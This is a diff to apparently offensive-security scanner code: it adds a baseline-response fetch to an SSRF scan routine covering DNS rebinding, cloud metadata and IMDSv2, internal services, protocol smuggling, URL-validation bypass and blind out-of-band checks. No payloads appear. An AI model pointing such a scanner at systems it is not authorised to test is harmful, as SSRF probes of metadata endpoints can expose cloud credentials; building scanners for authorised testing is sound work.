-    async def scan_target(self, url: str, param: str = "url", oast_domain: str = None) -> list[AdvancedSSRFFinding]:
-        """Scan a target for advanced SSRF vulnerabilities."""
+    async def scan_target(self, url: str, param: str = "url", oast_domain: str = None, baseline: str = "") -> list[AdvancedSSRFFinding]:
+        """Scan a target for advanced SSRF vulnerabilities with baseline awareness."""
         all_findings = []
 
         logger.info(f"[advanced_ssrf] Scanning {url} param={param}")
 
-        all_findings.extend(await self.scan_dns_rebinding(url, param))
-        all_findings.extend(await self.scan_imdsv2(url, param))
-        all_findings.extend(await self.scan_cloud_metadata(url, param))
-        all_findings.extend(await self.scan_internal_services(url, param))
-        all_findings.extend(await self.scan_protocol_smuggling(url, param))
-        all_findings.extend(await self.scan_url_validation_bypass(url, param))
+        # Fetch baseline if not provided
+        if not baseline:
+            try:
+                resp = await self.client.send(method="GET", url=url)
+                if resp and resp.status == 200:
+                    baseline = resp.text
+            except Exception:
+                baseline = ""
+
+        all_findings.extend(await self.scan_dns_rebinding(url, param, baseline))
+        all_findings.extend(await self.scan_imdsv2(url, param, baseline))
+        all_findings.extend(await self.scan_cloud_metadata(url, param, baseline))
+        all_findings.extend(await self.scan_internal_services(url, param, baseline))
+        all_findings.extend(await self.scan_protocol_smuggling(url, param, baseline))
+        all_findings.extend(await self.scan_url_validation_bypass(url, param, baseline))
         all_findings.extend(await self.scan_blind_ssrf_oast(url, param, oast_domain))
-        all_findings.extend(await self.scan_ssrf_via_documents(url, param))
+        all_findings.extend(await self.scan_ssrf_via_documents(url, param, baseline))
 
         self.findings.extend(all_findings)
         return all_findings
@@ -631,7 +631,7 @@ async def scan_advanced_ssrf(client, targets: list[tuple[str, str]], oast_domain
     Args:
         client: HTTP client
         targets: List of (url, param_name) tuples
-        oast_domain: Optional OAST domain for blind SSRF
+        oast_domain: Optional OAST domain for blind SSRF (callback correlation required externally)
     """
     scanner = AdvancedSSRFScanner(client)
     all_findings = []
